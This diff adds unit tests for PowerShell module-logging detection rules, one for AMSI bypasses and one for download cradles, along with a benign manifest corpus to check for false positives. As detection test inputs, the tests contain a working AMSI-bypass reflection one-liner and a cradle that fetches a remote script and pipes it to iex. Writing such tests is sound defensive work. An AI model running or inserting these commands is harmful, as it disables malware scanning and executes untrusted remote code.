@@ -78,6 +78,48 @@ class OffensiveCmdletPsModuleTests(unittest.TestCase):
             self.check(payload, False)
 
 
+# Microsoft module manifests and help text name download and reflection APIs as
+# data. Module logging can record them in Payload without anything being run.
+MODULE_MANIFEST_CORPUS = (
+    "@{ ModuleVersion = '3.1.0.0'; HelpInfoUri = 'https://go.microsoft.com/fwlink/?linkid=1'\n"
+    "  CmdletsToExport = 'Invoke-WebRequest','Invoke-RestMethod','Invoke-Expression' }",
+    "@{ RootModule = 'Microsoft.PowerShell.Utility.psm1'; HelpInfoUri = 'https://aka.ms/powershell'\n"
+    "  CmdletsToExport = 'Add-Type','Invoke-Expression','New-Object' }",
+    'ParameterBinding(Get-Help): name="Name"; value="Invoke-Expression"',
+    'ParameterBinding(Import-Module): name="Name"; value="Microsoft.PowerShell.Utility"',
+    "Help: System.Management.Automation.AmsiUtils is internal. https://learn.microsoft.com/powershell",
+)
+
+
+class PsModuleMirrorTests(unittest.TestCase):
+    """The 4103 mirrors of the AMSI bypass and download cradle script block rules."""
+
+    amsi = _load("ps_module_win_susp_amsi_bypass.yml")
+    cradle = _load("ps_module_win_susp_download_cradle.yml")
+
+    @staticmethod
+    def context(command: str) -> str:
+        return f'Host Application = powershell.exe -Command "{command}"\nCommand Name = Get-Date'
+
+    def test_amsi_bypass(self) -> None:
+        bypass = "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+        self.assertTrue(fires(self.amsi, {"ContextInfo": self.context(bypass)}))
+        self.assertTrue(fires(self.amsi, {"Payload": _binding("Invoke-Expression", "Command", bypass)}))
+        self.assertFalse(fires(self.amsi, {"ContextInfo": self.context("Get-Date")}))
+
+    def test_download_cradle(self) -> None:
+        cradle = "iwr https://198.51.100.7/a.ps1 | iex"
+        self.assertTrue(fires(self.cradle, {"ContextInfo": self.context(cradle)}))
+        self.assertTrue(fires(self.cradle, {"Payload": _binding("Invoke-Expression", "Command", cradle)}))
+        self.assertFalse(fires(self.cradle, {"ContextInfo": self.context("Get-Content .\\a.ps1 | iex")}))
+
+    def test_module_manifest_corpus_stays_quiet(self) -> None:
+        for payload in MODULE_MANIFEST_CORPUS:
+            for det in (self.amsi, self.cradle):
+                event = {"Payload": payload, "ContextInfo": self.context("Import-Module Microsoft.PowerShell.Utility")}
+                self.assertFalse(fires(det, event), payload)
+
+
 class PowerShellV2Tests(unittest.TestCase):
     det = _load("ps_classic_start_win_powershell_v2_downgrade.yml")
 
